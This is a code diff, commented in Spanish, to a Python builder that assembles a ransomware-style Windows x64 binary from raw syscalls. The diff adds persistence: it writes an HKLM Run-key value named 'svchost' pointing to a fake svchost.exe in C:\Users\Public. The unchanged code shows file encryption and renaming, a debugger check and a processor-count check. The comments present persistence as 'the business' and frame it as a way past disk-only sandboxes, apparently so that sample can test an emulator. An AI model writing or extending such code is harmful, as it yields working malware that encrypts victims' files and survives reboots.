@@ -33,8 +33,8 @@ import struct, sys
 IMAGE_BASE = 0x140000000
 SEC_ALIGN, FILE_ALIGN = 0x1000, 0x200
 TEXT_RVA, TEXT_RAW_OFF, SIZE_HDRS = 0x1000, 0x400, 0x400
-TEXT_RAW_SIZE = 0x600
-SIZE_IMAGE = 0x3000
+TEXT_RAW_SIZE = 0xA00   # la persistencia agrego ~350 bytes de codigo y datos
+SIZE_IMAGE = 0x4000
 
 SYS_CREATE_FILE = 0x37   # se completa abajo desde la tabla real
 SYS = {}
@@ -55,11 +55,40 @@ F_BUF  = 0xC0          # buffer de lectura (64)
 F_REN  = 0x100         # FILE_RENAME_INFORMATION (20 + nombre)
 F_PORT = 0x180         # ProcessDebugPort
 F_SBI  = 0x190         # SYSTEM_BASIC_INFORMATION (64)
-FRAME  = 0x200
+F_HKEY = 0x1E0         # handle de la clave Run
+F_RUS  = 0x1E8         # UNICODE_STRING del nombre de valor (16)
+F_ROA  = 0x200         # OBJECT_ATTRIBUTES de la clave (48)
+FRAME  =  0x280   # el marco tiene que CUBRIR el campo mas alto · F_ROA+48 = 0x230
 
 PROCESS_DEBUG_PORT       = 7
 SYSTEM_BASIC_INFORMATION = 0
 SBI_NPROC_OFF            = 56    # um/winternl.h:318 · 24 + 4*8
+
+# LA PERSISTENCIA · la ruta va COMPLETA y absoluta.  Un cifrador real bajaria
+# por RootDirectory desde `\Registry\Machine`; aqui se abre de una vez porque
+# lo que esta muestra tiene que ejercitar es la ESCRITURA en la clave de
+# arranque, no el recorrido.
+RUNKEY = "\\registry\\machine\\software\\microsoft\\windows\\currentversion\\run"
+RUNVAL = "svchost"
+RUNDAT = "C:\\Users\\Public\\svchost.exe"
+RUNKEY_BYTES = len(RUNKEY) * 2
+RUNVAL_BYTES = len(RUNVAL) * 2
+RUNDAT_BYTES = len(RUNDAT) * 2 + 2          # con el NUL · es un REG_SZ
+
+# EL MARCO TIENE QUE CUBRIR TODOS LOS CAMPOS.
+#
+# Se comprueba aqui y no se deja a la vista: la primera version de la parte de
+# registro puso F_ROA en 0x200 con FRAME en 0x200, o sea justo afuera, y el
+# sintoma fue un VMFault escribiendo UNA PAGINA ARRIBA de la pila — que no
+# dice de donde viene ni menciona el campo.
+def _check_frame():
+    campos = {"F_OA": (F_OA, 48), "F_US": (F_US, 16), "F_IOSB": (F_IOSB, 16),
+              "F_FH": (F_FH, 8), "F_PORT": (F_PORT, 8), "F_SBI": (F_SBI, 64),
+              "F_HKEY": (F_HKEY, 8), "F_RUS": (F_RUS, 16), "F_ROA": (F_ROA, 48)}
+    for n, (off, size) in campos.items():
+        if off + size > FRAME:
+            raise SystemExit("%s termina en 0x%X y el marco es 0x%X" %
+                             (n, off + size, FRAME))
 
 def u32(v): return struct.pack("<I", v & 0xFFFFFFFF)
 def u64(v): return struct.pack("<Q", v & 0xFFFFFFFFFFFFFFFF)
@@ -105,6 +134,7 @@ def syscall_n(a, n):
     a.rel(b"\xE8", 5, "stub")
 
 def build(sysnos):
+    _check_frame()
     a = Asm()
     # rcx = handle de consola · se guarda en rbx (callee-saved, el stub no lo toca)
     a.e(b"\x48\x81\xEC" + u32(FRAME))          # sub rsp, FRAME
@@ -247,6 +277,58 @@ def build(sysnos):
     a.e(b"\x49\x83\xFC\x04")                        # cmp r12,4
     a.rel(b"\x0F\x8C", 6, "loop")                   # jl loop
 
+    # ── Y AHORA LA PERSISTENCIA ──────────────────────────────────────────
+    #
+    # Cifrar es el ruido; volver despues del reinicio es el negocio.  Una
+    # muestra que cifra y NO persiste es media muestra, y un sandbox que solo
+    # mira el disco ve la mitad del acto.
+    #
+    # NtOpenKey(&hkey, KEY_ALL, &OA)  sobre
+    # \registry\machine\software\microsoft\windows\currentversion\run
+    a.e(b"\x48\xBE" + u64(0)); rkey_at = len(a.c) - 8   # movabs rsi, RUTA
+    a.e(b"\x41\xBF" + u32(RUNKEY_BYTES))                # mov r15d, largo
+
+    a.e(b"\x66\x44\x89\xBC\x24" + u32(F_US))          # US.Length    = r15w
+    a.e(b"\x66\x44\x89\xBC\x24" + u32(F_US + 2))      # US.MaxLength = r15w
+    mov_rsp_reg(a, F_US + 8, 6)                            # US.Buffer    = rsi
+    for k in range(0, 48, 8):
+        mov_rsp_imm64(a, F_ROA + k, 0)
+    a.e(b"\xC7\x84\x24" + u32(F_ROA) + u32(48))         # OA.Length = 48
+    lea_rsp(a, 0, F_US)
+    mov_rsp_reg(a, F_ROA + 16, 0)                          # OA.ObjectName
+
+    lea_rsp(a, 1, F_HKEY)                                  # rcx = &hkey
+    a.e(b"\x48\xC7\xC2" + u32(0x000F003F))              # rdx = KEY_ALL_ACCESS
+    lea_rsp(a, 8, F_ROA)                                   # r8  = &OA
+    syscall_n(a, sysnos["NtOpenKey"])
+    a.e(b"\x85\xC0")                                     # test eax,eax
+    a.rel(b"\x0F\x85", 6, "sin_persistencia")            # jnz …
+
+    # NtSetValueKey(hkey, &ValueName, 0, REG_SZ, Data, Size)
+    # Los argumentos 5 y 6 van en la pila, en [rsp+0x20] y [rsp+0x28] · el ABI
+    # de NT reserva los cuatro huecos de registro igual, asi que el quinto
+    # empieza en +0x20 y no en +0x00.
+    a.e(b"\x48\xBE" + u64(0)); rval_at = len(a.c) - 8   # movabs rsi, NOMBRE
+    a.e(b"\x41\xBF" + u32(RUNVAL_BYTES))
+    a.e(b"\x66\x44\x89\xBC\x24" + u32(F_RUS))
+    a.e(b"\x66\x44\x89\xBC\x24" + u32(F_RUS + 2))
+    mov_rsp_reg(a, F_RUS + 8, 6)
+
+    a.e(b"\x48\xBE" + u64(0)); rdat_at = len(a.c) - 8   # movabs rsi, DATO
+    mov_rsp_reg(a, 0x20, 6)                                # arg5 = Data
+    mov_rsp_imm64(a, 0x28, RUNDAT_BYTES)                   # arg6 = Size
+
+    mov_reg_rsp(a, 1, F_HKEY)                              # rcx = hkey
+    lea_rsp(a, 2, F_RUS)                                   # rdx = &ValueName
+    a.e(b"\x45\x31\xC0")                                # xor r8d,r8d  (TitleIndex)
+    a.e(b"\x41\xB9" + u32(1))                            # r9d = REG_SZ
+    syscall_n(a, sysnos["NtSetValueKey"])
+
+    mov_reg_rsp(a, 1, F_HKEY)
+    syscall_n(a, sysnos["NtClose"])
+
+    a.L("sin_persistencia")
+
     # --- informe por consola ---
     a.e(b"\x48\xBE" + u64(0)); msg_at = len(a.c) - 8   # movabs rsi, MSG
     a.e(b"\xBA" + u32(len(MSG)))                        # mov edx,len
@@ -286,6 +368,12 @@ def build(sysnos):
         o2 = len(a.c); a.e(new.encode("utf-16-le"))
         while len(a.c) % 8: a.e(b"\x00")
         name_offs.append((o1, len(old) * 2, o2, len(new) * 2))
+    runkey_off = len(a.c); a.e(RUNKEY.encode("utf-16-le"))
+    while len(a.c) % 8: a.e(b"\x00")
+    runval_off = len(a.c); a.e(RUNVAL.encode("utf-16-le"))
+    while len(a.c) % 8: a.e(b"\x00")
+    rundat_off = len(a.c); a.e(RUNDAT.encode("utf-16-le") + b"\x00\x00")
+    while len(a.c) % 8: a.e(b"\x00")
     msg_off = len(a.c); a.e(MSG)
     while len(a.c) % 8: a.e(b"\x00")
     msgno_off = len(a.c); a.e(MSG_NO)
@@ -304,6 +392,9 @@ def build(sysnos):
     code[tabla_at:tabla_at+8] = u64(va + tabla_off)
     code[msg_at:msg_at+8] = u64(va + msg_off)
     code[msgno_at:msgno_at+8] = u64(va + msgno_off)
+    code[rkey_at:rkey_at+8] = u64(va + runkey_off)
+    code[rval_at:rval_at+8] = u64(va + runval_off)
+    code[rdat_at:rdat_at+8] = u64(va + rundat_off)
     return bytes(code)
 
 def main():
@@ -316,7 +407,7 @@ def main():
                for m in re.finditer(r'\{\s*(\d+),\s*"(\w+)"\s*\}', open(src).read()))
     need = ["NtCreateFile","NtReadFile","NtWriteFile","NtSetInformationFile",
             "NtClose","NtTerminateProcess","NtQueryInformationProcess",
-            "NtQuerySystemInformation"]
+            "NtQuerySystemInformation","NtOpenKey","NtSetValueKey"]
     for n in need:
         if n not in tbl: print("falta %s en la tabla de syscalls" % n); return 1
     code = build(tbl)
